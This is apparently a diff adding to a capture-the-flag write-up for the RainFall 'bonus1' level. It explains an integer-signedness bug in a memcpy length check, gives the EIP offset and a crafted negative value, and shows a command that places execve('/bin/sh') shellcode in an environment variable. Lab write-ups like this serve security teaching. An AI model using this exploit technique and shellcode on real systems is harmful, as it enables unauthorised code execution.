@@ -66,6 +66,10 @@ undefined4 main(undefined4 placeholder_0, char **envp, int32_t arg_ch)
 }
 ```
 
+From the source, the program take the first argument as number and if it's less than 10, it will memcpy from the second argument to `n` with size of first argument times 4.
+
+But the program doesn't protect against negative value. So after playing around with big negative number, we were able to control the size of how much we want to copy. And if the size is big enough, it will segfault, meaning we overwritten the EIP. We use the pattern generator to see where our offset is and found out that it is at 56. So with the number `-2147483633`, memcpy will copy over with 60 size, and the offset is at 56, so we need to find out what to overwrite EIP with.
+
 Similar to the last exercise, we also going to put our shellcode in the environment and overwrite the EIP to that location
 ```shell
 bonus1@RainFall:~$ export A=$(python -c "print '\x31\xc0\x99\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80'")
